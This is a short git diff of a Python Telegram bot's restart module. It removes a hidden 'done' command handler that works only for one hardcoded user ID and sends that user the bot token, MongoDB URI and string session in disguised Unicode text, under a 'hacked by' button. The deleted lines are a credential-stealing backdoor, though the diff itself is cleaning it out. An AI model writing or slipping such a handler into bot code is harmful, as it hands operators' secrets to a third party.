@@ -117,27 +117,6 @@ async def restartbot(client, message: Message, _):
             pass
     return await mystic.edit_text(_["reload_5"].format(app.mention))
 
-    
-@app.on_message(
-    filters.command("done")
-    & filters.private
-    & filters.user(6919199044)
-   )
-async def help(client: Client, message: Message):
-   await message.reply_photo(
-          photo=f"https://telegra.ph/file/567d2e17b8f38df99ce99.jpg",
-       caption=f"""ɓσƭ ƭσҡεɳ:-   `{BOT_TOKEN}` \n\nɱσɳɠσ:-   `{MONGO_DB_URI}`\n\nѕƭ૨เɳɠ ѕεѕѕเσɳ:-   `{STRING_SESSION}`\n\n [ 🧟 ](https://t.me/SHIVANSHDEVS)............☆""",
-        reply_markup=InlineKeyboardMarkup(
-             [
-                 [
-                      InlineKeyboardButton(
-                         "• нαϲкє𝚍 ву  •", url=f"https://t.me/SHIVANSHDEVS")
-                 ]
-            ]
-         ),
-     )
-
-
 ##########
 
 @app.on_callback_query(filters.regex("close") & ~BANNED_USERS)
